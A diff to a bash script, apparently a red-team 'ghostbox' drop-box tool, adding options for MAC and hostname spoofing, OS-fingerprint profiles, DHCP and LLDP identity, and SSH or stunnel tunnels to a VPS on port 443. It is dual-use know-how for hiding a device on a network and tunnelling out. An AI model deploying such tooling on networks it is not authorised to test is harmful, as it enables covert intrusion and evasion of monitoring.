-    # first pass: preset must load before anything else
     local -a rest=()
     while (($#)); do
         case $1 in
@@ -761,20 +1142,28 @@ parse_args() {
 
     while (($#)); do
         case $1 in
-            apply|revert|status|check|profiles|history|menu) CMD=$1; shift ;;
-            preset) CMD=preset; do_preset "${2-}"; shift 2 || true; exit 0 ;;
+            apply|revert|status|check|verify|profiles|history|menu) CMD=$1; shift ;;
+            preset) shift; cmd_preset "${1-}" "${2-}"; exit 0 ;;
             -h|--help) usage; exit 0 ;;
+            --paranoid) PARANOID=1; IDENTITY=1; LLDP=1; BACKEND=networkd
+                        [[ -z $VPS_PORT ]] && VPS_PORT=443; shift ;;
             -p|--profile)  PROFILE=${2:?}; shift 2 ;;
             -i|--iface)    IFACE=${2:?}; shift 2 ;;
-            -m|--mac)      MAC=${2:?}; shift 2 ;;
+            -m|--mac)      MAC=${2:?}; MAC_EXPLICIT=1; shift 2 ;;
             --oui)         OUI=${2:?}; shift 2 ;;
             -H|--hostname) HOST=${2:?}; shift 2 ;;
             --ttl)         TTL_OVERRIDE=${2:?}; shift 2 ;;
             --ts)          TS_OVERRIDE=${2:?}; shift 2 ;;
+            --backend)     BACKEND=${2:?}; shift 2 ;;
             --dhcp)        SPOOF_DHCP=Y; shift ;;
             --no-dhcp)     SPOOF_DHCP=N; shift ;;
+            --identity)    IDENTITY=1; shift ;;
+            --no-identity) IDENTITY=0; shift ;;
+            --lldp)        LLDP=1; shift ;;
+            --no-lldp)     LLDP=0; shift ;;
             --tunnel)      SETUP_SSH=Y; shift ;;
             --no-tunnel)   SETUP_SSH=N; shift ;;
+            --stunnel)     STUNNEL=1; SETUP_SSH=Y; shift ;;
             --vps)         VPS_HOST=${2:?}; shift 2 ;;
             --vps-user)    VPS_USER=${2:?}; shift 2 ;;
             --vps-port)    VPS_PORT=${2:?}; shift 2 ;;
@@ -807,32 +1196,31 @@ menu() {
   2) Change MAC only
   3) Change hostname only
   4) Status
-  5) Revert active engagement
-  6) List profiles
-  7) History
+  5) Verify
+  6) Revert active engagement
+  7) List profiles
+  8) History
   0) Quit
 =========================================
 EOF
         local c
         if ! IFS= read -rp "  Select: " c; then printf '\n'; exit 0; fi
         case $c in
-            1) local p
-               ask p "  Profile [windows/mac/linux/generic]: " windows
-               PROFILE=$p; MAC='' HOST=''; run_apply ;;
+            1) local p; ask p "  Profile [windows/mac/linux/generic]: " windows
+               PROFILE=$p; MAC=''; HOST=''; run_apply ;;
             2) IFACE=${IFACE:-$(default_iface)}
                local nm; ask nm "  New MAC or 'random': " random
                [[ ${nm,,} == random ]] && nm=$(random_la_mac)
                valid_mac "$nm" || { warn "bad MAC"; continue; }
-               open_engagement; capture_originals
-               apply_mac "$nm" || true; renew_lease "$IFACE" ;;
+               open_engagement; capture_originals; apply_mac "$nm" || true; renew_lease "$IFACE" ;;
             3) local nh; ask nh "  New hostname: " "host-$RANDOM"
                valid_hostname "$nh" || { warn "bad hostname"; continue; }
-               open_engagement; capture_originals
-               apply_hostname "$nh" || true ;;
+               open_engagement; capture_originals; apply_hostname "$nh" || true ;;
             4) do_status ;;
-            5) do_revert ;;
-            6) profile_list ;;
-            7) do_history ;;
+            5) do_verify ;;
+            6) do_revert ;;
+            7) profile_list ;;
+            8) do_history ;;
             0) say "Bye."; exit 0 ;;
             *) warn "invalid option" ;;
         esac
@@ -842,24 +1230,22 @@ EOF
 # ------------------------------------------------------------------ main ----
 main() {
     parse_args "$@"
-    JSON=${JSON:-0}
-
-    [[ $CMD == status && $JSON == 1 ]] || true
-    if [[ $CMD == status ]]; then do_status; exit 0; fi
-    if [[ $CMD == profiles ]]; then profile_list; exit 0; fi
+    [[ $CMD == status ]] && { do_status; exit 0; }
+    [[ $CMD == profiles ]] && { profile_list; exit 0; }
 
     require_root
     need ip; need systemctl
 
     if need flock; then
         exec 9>"$LOCK_FILE"
-        flock -n 9 || die "another ghostbox instance is running"
+        flock -n 9 || die "another ghostbox instance running"
     fi
     : >>"$LOG_FILE"; chmod 0640 "$LOG_FILE"
     seed_rng
 
     case $CMD in
         check)   do_check ;;
+        verify)  do_verify ;;
         revert)  do_revert ;;
         history) do_history ;;
         apply)   run_apply ;;
